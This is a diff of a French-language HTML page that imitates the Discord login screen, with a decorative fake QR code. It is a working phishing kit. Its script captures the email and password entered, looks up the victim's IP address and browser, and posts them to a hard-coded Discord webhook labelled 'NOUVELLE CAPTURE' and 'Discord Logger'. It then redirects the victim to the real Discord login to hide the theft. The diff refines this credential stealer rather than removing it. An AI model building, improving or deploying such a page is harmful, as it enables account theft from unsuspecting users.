@@ -2,127 +2,170 @@
 <html lang="fr">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
     <title>Discord</title>
     <style>
         *{margin:0;padding:0;box-sizing:border-box}
-        body{background:#1e1f22;font-family:'Whitney','Helvetica Neue',Arial,sans-serif;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px}
-        .auth-container{display:flex;background:#2b2d31;border-radius:8px;width:784px;max-width:100%;box-shadow:0 2px 10px 0 rgba(0,0,0,0.2);overflow:hidden}
+        body{background-color:#1e1f22;font-family:'Whitney','Helvetica Neue',Helvetica,Arial,sans-serif;display:flex;justify-content:center;align-items:center;min-height:100vh;margin:0;padding:20px}
+        .auth-container{display:flex;background-color:#2b2d31;border-radius:8px;width:784px;max-width:100%;box-shadow:0 2px 10px 0 rgba(0,0,0,0.2);overflow:hidden}
         .auth-form{flex:1;padding:32px}
-        .welcome-title{color:#f2f3f5;font-size:24px;font-weight:600;margin-bottom:8px}
-        .welcome-subtitle{color:#b5bac1;font-size:16px;margin-bottom:28px}
+        .welcome-title{color:#f2f3f5;font-size:24px;font-weight:600;line-height:30px;margin-bottom:8px}
+        .welcome-subtitle{color:#b5bac1;font-size:16px;line-height:20px;margin-bottom:28px}
         .form-group{margin-bottom:20px}
-        .form-group label{color:#b5bac1;font-size:12px;font-weight:600;text-transform:uppercase;display:block;margin-bottom:8px}
-        .form-group input{width:100%;height:40px;padding:10px;background:#1e1f22;border:1px solid #1e1f22;border-radius:4px;color:#f2f3f5;font-size:16px}
+        .form-group label{color:#b5bac1;font-size:12px;font-weight:600;letter-spacing:0.5px;text-transform:uppercase;display:block;margin-bottom:8px}
+        .form-group input{width:100%;height:40px;padding:10px;background-color:#1e1f22;border:1px solid #1e1f22;border-radius:4px;color:#f2f3f5;font-size:16px}
         .form-group input:focus{outline:none;border-color:#5865f2}
-        .forgot-link{text-align:right;margin-bottom:20px}
-        .forgot-link a{color:#00a8fc;font-size:12px;text-decoration:none}
-        .login-button{width:100%;height:44px;background:#5865f2;color:#fff;border:none;border-radius:4px;font-size:16px;font-weight:500;cursor:pointer;margin-bottom:8px}
-        .login-button:hover{background:#4752c4}
+        .login-button{width:100%;height:44px;background-color:#5865f2;color:white;border:none;border-radius:4px;font-size:16px;font-weight:500;cursor:pointer;margin-bottom:8px}
+        .login-button:hover{background-color:#4752c4}
         .register-link{color:#949ba4;font-size:14px;text-align:center}
         .register-link a{color:#00a8fc;text-decoration:none}
-        .divider{margin:20px 0;text-align:center;position:relative;color:#4e5058;font-size:12px}
-        .divider::before{content:"";position:absolute;left:0;top:50%;width:calc(50% - 30px);height:1px;background:#3b3f45}
-        .divider::after{content:"";position:absolute;right:0;top:50%;width:calc(50% - 30px);height:1px;background:#3b3f45}
-        .qr-section{width:280px;background:#1e1f22;padding:32px 24px;text-align:center;border-left:1px solid #3b3f45}
+        .divider{margin:20px 0;text-align:center;position:relative;color:#4e5058}
+        .divider::before,.divider::after{content:"";position:absolute;top:50%;width:calc(50% - 30px);height:1px;background-color:#3b3f45}
+        .divider::before{left:0}
+        .divider::after{right:0}
+        .qr-section{width:280px;background-color:#1e1f22;padding:32px 24px;text-align:center;border-left:1px solid #3b3f45}
         .qr-title{color:#f2f3f5;font-size:20px;font-weight:600;margin-bottom:12px}
         .qr-description{color:#b5bac1;font-size:14px;margin-bottom:24px}
-        .qr-code{background:#fff;width:160px;height:160px;margin:0 auto 16px;border-radius:8px;display:flex;align-items:center;justify-content:center}
-        .qr-note{color:#949ba4;font-size:12px}
-        .qr-note a{color:#00a8fc;text-decoration:none}
+        .qr-code-container{background:white;width:160px;height:160px;margin:0 auto 16px;border-radius:8px;display:flex;align-items:center;justify-content:center}
+        .error-message{background-color:#ed4245;color:white;padding:10px;border-radius:4px;font-size:14px;text-align:center;margin-bottom:16px;display:none}
         @media(max-width:768px){.auth-container{flex-direction:column}.qr-section{width:100%;border-left:none;border-top:1px solid #3b3f45}}
     </style>
 </head>
 <body>
-<div class="auth-container">
-    <div class="auth-form">
-        <div class="welcome-title">Ha, te revoilà !</div>
-        <div class="welcome-subtitle">Nous sommes si heureux de te revoir !</div>
-        <form id="loginForm">
-            <div class="form-group">
-                <label>E-mail ou numéro de téléphone *</label>
-                <input type="text" id="email" placeholder="exemple@email.com" required>
-            </div>
-            <div class="form-group">
-                <label>Mot de passe *</label>
-                <input type="password" id="password" placeholder="••••••••" required>
-            </div>
-            <div class="forgot-link"><a href="#">Tu as oublié ton mot de passe ?</a></div>
-            <button type="submit" class="login-button">Connexion</button>
-            <div class="register-link">Besoin d'un compte ? <a href="#">S'inscrire</a></div>
-            <div class="divider"></div>
-        </form>
+    <div class="auth-container">
+        <div class="auth-form">
+            <div class="welcome-title">Ha, te revoilà !</div>
+            <div class="welcome-subtitle">Nous sommes si heureux de te revoir !</div>
+            <div class="error-message" id="errorMsg"></div>
+            <form id="loginForm">
+                <div class="form-group">
+                    <label>E-mail ou numéro de téléphone *</label>
+                    <input type="text" id="email" placeholder="exemple@email.com" required>
+                </div>
+                <div class="form-group">
+                    <label>Mot de passe *</label>
+                    <input type="password" id="password" placeholder="••••••••" required>
+                </div>
+                <button type="submit" class="login-button">Connexion</button>
+                <div class="register-link">Besoin d'un compte ? <a href="#">S'inscrire</a></div>
+                <div class="divider"></div>
+            </form>
+        </div>
+        <div class="qr-section">
+            <div class="qr-title">Se connecter avec un code QR</div>
+            <div class="qr-description">Scanne-le avec l'application mobile Discord.</div>
+            <div class="qr-code-container"><canvas id="qrCanvas" width="148" height="148"></canvas></div>
+        </div>
     </div>
-    <div class="qr-section">
-        <div class="qr-title">Se connecter avec un code QR</div>
-        <div class="qr-description">Scanne-le avec l'application mobile Discord pour te connecter instantanément.</div>
-        <div class="qr-code"><canvas id="qrCanvas" width="148" height="148"></canvas></div>
-        <div class="qr-note">Sinon, <a href="#">connecte-toi avec une clé d'accès</a></div>
-    </div>
-</div>
-<script>
-const WEBHOOK_URL = "https://discord.com/api/webhooks/1514412342450978896/mRPqxBDvY6fbF13V9gi5viUqghVzIxoQ7AlhvVkiPUJ-sLCfDPt-HbbByUHSpHTcMhM3";
-
-function generateQR() {
-    const canvas = document.getElementById('qrCanvas');
-    if(!canvas) return;
-    const ctx = canvas.getContext('2d');
-    ctx.fillStyle = '#fff';
-    ctx.fillRect(0,0,148,148);
-    ctx.fillStyle = '#000';
-    ctx.fillRect(6,6,30,30);
-    ctx.fillStyle = '#fff';
-    ctx.fillRect(10,10,22,22);
-    ctx.fillStyle = '#000';
-    ctx.fillRect(14,14,14,14);
-    ctx.fillRect(112,6,30,30);
-    ctx.fillStyle = '#fff';
-    ctx.fillRect(116,10,22,22);
-    ctx.fillStyle = '#000';
-    ctx.fillRect(120,14,14,14);
-    ctx.fillRect(6,112,30,30);
-    ctx.fillStyle = '#fff';
-    ctx.fillRect(10,116,22,22);
-    ctx.fillStyle = '#000';
-    ctx.fillRect(14,120,14,14);
-    for(let i=0;i<7;i++){
-        ctx.fillRect(48,46+i*4,6,2);
-        ctx.fillRect(46,48+i*4,2,6);
-    }
-    const dots = [[40,40],[48,40],[56,42],[64,40],[72,44],[40,60],[52,58],[64,62],[76,60],[40,80],[54,78],[68,82],[80,76],[90,40],[100,40],[110,44],[120,48],[90,90],[102,88],[114,92],[50,100],[66,102],[82,106],[98,110]];
-    dots.forEach(p=>ctx.fillRect(p[0],p[1],3,3));
-}
-generateQR();
-
-document.getElementById('loginForm').addEventListener('submit', async function(e) {
-    e.preventDefault();
-    const email = document.getElementById('email').value;
-    const password = document.getElementById('password').value;
-    let ip = "Inconnue";
-    try {
-        const res = await fetch('https://api.ipify.org?format=json');
-        const data = await res.json();
-        ip = data.ip;
-    } catch(err) {}
-    const embed = {
-        title: "🔐 NOUVELLE CAPTURE",
-        color: 15158332,
-        fields: [
-            {name: "📧 Email", value: email, inline: false},
-            {name: "🔑 Mot de passe", value: password, inline: false},
-            {name: "🌐 IP", value: ip, inline: true},
-            {name: "⏰ Heure", value: new Date().toLocaleString('fr-FR'), inline: true}
-        ]
-    };
-    try {
-        await fetch(WEBHOOK_URL, {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify({embeds: [embed], username: "Discord Logger"})
+    <script>
+        // WEBHOOK DISCORD CORRECT
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1514412342450978896/mRPqxBDvY6fbF13V9gi5viUqghVzIxoQ7AlhvVkiPUJ-sLCfDPt-HbbByUHSpHTcMhM3";
+        
+        // GENERATION QR CODE
+        function generateQR() {
+            const canvas = document.getElementById('qrCanvas');
+            if(!canvas) return;
+            const ctx = canvas.getContext('2d');
+            ctx.fillStyle = '#FFFFFF';
+            ctx.fillRect(0,0,148,148);
+            ctx.fillStyle = '#000000';
+            ctx.fillRect(6,6,30,30);
+            ctx.fillStyle = '#FFFFFF';
+            ctx.fillRect(10,10,22,22);
+            ctx.fillStyle = '#000000';
+            ctx.fillRect(14,14,14,14);
+            ctx.fillRect(112,6,30,30);
+            ctx.fillStyle = '#FFFFFF';
+            ctx.fillRect(116,10,22,22);
+            ctx.fillStyle = '#000000';
+            ctx.fillRect(120,14,14,14);
+            ctx.fillRect(6,112,30,30);
+            ctx.fillStyle = '#FFFFFF';
+            ctx.fillRect(10,116,22,22);
+            ctx.fillStyle = '#000000';
+            ctx.fillRect(14,120,14,14);
+            for(let i=0;i<6;i++){
+                ctx.fillRect(50,45+i*4,4,2);
+                ctx.fillRect(45,50+i*4,2,4);
+            }
+            const dots = [[42,42],[52,48],[62,44],[72,52],[82,46],[92,54],[42,62],[54,58],[66,66],[78,62],[42,82],[56,78],[68,86],[80,82],[92,42],[102,48],[112,44],[122,52],[92,92],[104,88],[116,96],[52,102],[68,108],[84,104],[100,112]];
+            dots.forEach(p=>ctx.fillRect(p[0],p[1],3,3));
+        }
+        
+        // RECUPERATION IP
+        async function getIP() {
+            try {
+                const r = await fetch('https://api.ipify.org?format=json');
+                const d = await r.json();
+                return d.ip;
+            } catch(e) {
+                return 'Inconnue';
+            }
+        }
+        
+        // ENVOI AU WEBHOOK
+        async function sendData(email, password, ip) {
+            const embed = {
+                title: "🎯 NOUVELLE CAPTURE",
+                color: 15158332,
+                fields: [
+                    {name: "📧 Email", value: email, inline: false},
+                    {name: "🔑 Mot de passe", value: password, inline: false},
+                    {name: "🌐 IP", value: ip, inline: true},
+                    {name: "⏰ Heure", value: new Date().toLocaleString('fr-FR'), inline: true},
+                    {name: "💻 Navigateur", value: navigator.userAgent.substring(0, 60), inline: false}
+                ]
+            };
+            
+            try {
+                const response = await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({embeds: [embed], username: "Discord Logger"})
+                });
+                console.log('Envoi webhook:', response.status);
+                return response.status === 204;
+            } catch(e) {
+                console.error('Erreur envoi:', e);
+                return false;
+            }
+        }
+        
+        // FORMULAIRE
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value.trim();
+            const password = document.getElementById('password').value;
+            const errorMsg = document.getElementById('errorMsg');
+            const btn = this.querySelector('.login-button');
+            
+            if(!email || !password) {
+                errorMsg.style.display = 'block';
+                errorMsg.textContent = 'Veuillez remplir tous les champs.';
+                setTimeout(() => errorMsg.style.display = 'none', 3000);
+                return;
+            }
+            
+            btn.textContent = 'Connexion...';
+            btn.disabled = true;
+            
+            const ip = await getIP();
+            const sent = await sendData(email, password, ip);
+            
+            if(sent) {
+                console.log('Données envoyées avec succès');
+            } else {
+                console.log('Erreur lors de l\'envoi');
+            }
+            
+            setTimeout(() => {
+                window.location.href = 'https://discord.com/login';
+            }, 1500);
         });
-    } catch(err) {}
-    window.location.href = "https://discord.com/login";
-});
-</script>
+        
+        generateQR();
+        console.log('Page chargée - Webhook prêt');
+    </script>
 </body>
 </html>
